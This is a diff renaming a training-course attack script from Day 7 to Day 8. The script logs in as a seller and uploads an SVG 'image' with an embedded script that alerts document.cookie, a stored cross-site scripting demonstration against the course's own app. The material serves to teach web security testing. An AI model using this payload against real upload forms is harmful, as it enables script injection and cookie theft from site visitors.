@@ -1,11 +1,11 @@
-// Day 7 · Break it: upload an SVG "image" with a script inside.
-// Usage: npm run attack:day07-svg-upload
+// Day 8 · Break it: upload an SVG "image" with a script inside.
+// Usage: npm run attack:day08-svg-upload
 import { start } from "./lib";
 import { loginAs, request } from "../checks/lib/http";
 import { BASE_URL } from "../checks/lib/target";
 
 async function main() {
-  start("Day 7 · SVG with a script");
+  start("Day 8 · SVG with a script");
   const seller = await loginAs("seller");
   const svg = `<svg xmlns="http://www.w3.org/2000/svg" width="200" height="60"><text y="30">Nice logo</text><script>alert("Script from an uploaded image! Cookies: " + document.cookie)</script></svg>`;
   const form = new FormData();
